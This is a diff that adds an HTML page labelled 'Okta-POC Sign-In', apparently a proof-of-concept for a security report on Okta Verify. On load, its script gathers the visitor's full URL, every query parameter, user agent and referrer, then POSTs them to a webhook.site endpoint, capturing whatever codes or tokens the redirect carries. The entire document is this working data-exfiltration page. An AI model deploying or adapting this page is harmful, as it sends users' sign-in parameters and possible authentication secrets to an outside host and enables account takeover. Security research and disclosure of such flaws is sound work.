@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Okta-POC Sign-In</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    body { font-family: -apple-system, BlinkMacSystemFont, sans-serif; padding: 30px; max-width: 600px; margin: auto; }
+    pre { background: #f4f4f4; padding: 15px; border-radius: 8px; overflow-x: auto; font-size: 13px; }
+    h2 { color: #007dc1; }
+    .success { color: green; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h2>Browser opened by Okta-POC Verify</h2>
+  <p id="status">Capturing evidence...</p>
+
+  <h3>Request Details</h3>
+  <pre id="output">Loading...</pre>
+
+  <script>
+    // WEBHOOK.SITE URL AS LOGGER
+    const WEBHOOK_URL = "https://webhook.site/4df140ba-bf32-4613-b3d6-ffc3d188cfc2";
+
+    const data = {
+      full_url: window.location.href,
+      query_params: Object.fromEntries(new URLSearchParams(window.location.search)),
+      user_agent: navigator.userAgent,
+      timestamp: new Date().toISOString(),
+      referrer: document.referrer || null
+    };
+
+    // Show on page
+    document.getElementById('output').textContent = JSON.stringify(data, null, 2);
+
+    // Send to webhook.site
+    fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify(data, null, 2)
+    })
+    .then(() => {
+      document.getElementById('status').innerHTML = '<span class="success">✓ Evidence successfully sent to webhook.site</span>';
+    })
+    .catch(err => {
+      document.getElementById('status').textContent = "Failed to send to webhook: " + err;
+    });
+
+    console.log("=== Okta Verify Evidence ===");
+    console.log(data);
+  </script>
+</body>
+</html>
